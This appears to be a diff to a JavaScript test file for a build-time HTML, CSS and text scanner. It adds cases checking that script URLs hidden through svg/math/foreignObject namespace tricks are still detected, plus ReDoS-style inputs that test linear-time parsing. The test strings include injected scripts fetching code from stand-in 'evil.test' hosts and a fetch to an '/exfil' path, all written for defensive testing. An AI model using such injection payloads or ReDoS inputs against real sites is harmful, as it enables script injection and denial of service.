@@ -771,6 +771,28 @@ describe("build-budget.mjs config, glob, and linear-time parser tests", () => {
     ]) {
       assert.ok(noscriptAndBarrierHtml.resourceUrls.some((r) => r.url === u), `Expected resource URL ${u}`);
     }
+
+    // Integration-point open-HTML-child barrier blocks </foreignObject>, and nested <svg>/<math> preserves namespace
+    const foreignNsHtml = scanHtmlDocument(
+      '<svg><foreignObject><div></foreignObject><script/>fetch("https://fo-div-script.evil.test/a.js")</script></svg>' +
+        '<svg><foreignObject><div></foreignObject><title/><!--</title><script src="https://fo-div-title.evil.test/b.js"></script></svg>' +
+        '<svg><math><foreignObject><script/>fetch("https://svg-math-fo.evil.test/c.js")</script></foreignObject></math></svg>' +
+        '<math><svg><mi><title/><!--</title><script src="https://math-svg-mi.evil.test/d.js"></script></mi></svg></math>' +
+        '<math><annotation-xml encoding="application/svg+xml"><svg><foreignObject><script/>fetch("https://math-ann-svg.evil.test/e.js")</script></foreignObject></svg></annotation-xml></math>',
+    );
+    for (const u of [
+      "https://fo-div-title.evil.test/b.js",
+      "https://math-svg-mi.evil.test/d.js",
+    ]) {
+      assert.ok(foreignNsHtml.resourceUrls.some((r) => r.url === u), `Expected resource URL ${u}`);
+    }
+    for (const s of [
+      "https://fo-div-script.evil.test/a.js",
+      "https://svg-math-fo.evil.test/c.js",
+      "https://math-ann-svg.evil.test/e.js",
+    ]) {
+      assert.ok(foreignNsHtml.inlineScripts.some((body) => body.includes(s)), `Expected inline script ${s}`);
+    }
     const unicodeTextUrls = extractExplicitUrlsFromText('const city = "İstanbul"; fetch("https://unicode-js.evil.test/b.js");');
     assert.deepEqual(unicodeTextUrls, [{ url: "https://unicode-js.evil.test/b.js", isNamespaceContext: false }]);
     const ipv6Text = extractExplicitUrlsFromText('// comment\nfetch("https://[2001:db8::2]/exfil"); fetch("//proto-js.evil.test/p.js"); fetch("///triple-slash.evil.test/t.js");');
@@ -784,14 +806,20 @@ describe("build-budget.mjs config, glob, and linear-time parser tests", () => {
     assert.equal(doctypeUrls.length, 1);
     assert.equal(doctypeUrls[0].isNamespaceContext, false);
 
-    // Adversarial ReDoS inputs (200k chars each) must finish rapidly
+    // Adversarial ReDoS & O(N^2) inputs (200k+ chars each) must finish rapidly in strictly O(N) time
     const t0 = Date.now();
     const evilHtml = "<div " + "a=".repeat(50_000) + "<script>" + "x".repeat(50_000);
+    const evilComments = "<!--[-->".repeat(20_000);
+    const evilEscapedScript = "<script><!--" + "<x".repeat(40_000) + "</script>";
     const evilCss = "/* " + "a".repeat(100_000) + " @font-face { src: url('a.woff2'); }";
     const evilText = "http:".repeat(40_000);
+    const evilProtoText = '"//a"'.repeat(40_000);
     scanHtmlDocument(evilHtml);
+    scanHtmlDocument(evilComments);
+    scanHtmlDocument(evilEscapedScript);
     const cssRes = scanCssDocument(evilCss);
     extractExplicitUrlsFromText(evilText);
+    extractExplicitUrlsFromText(evilProtoText);
     const elapsed = Date.now() - t0;
     assert.equal(cssRes.fontFaces.length, 0); // inside unclosed comment
     assert.ok(elapsed < 1000, `Expected linear-time parsers to finish <1000ms, took ${elapsed}ms`);
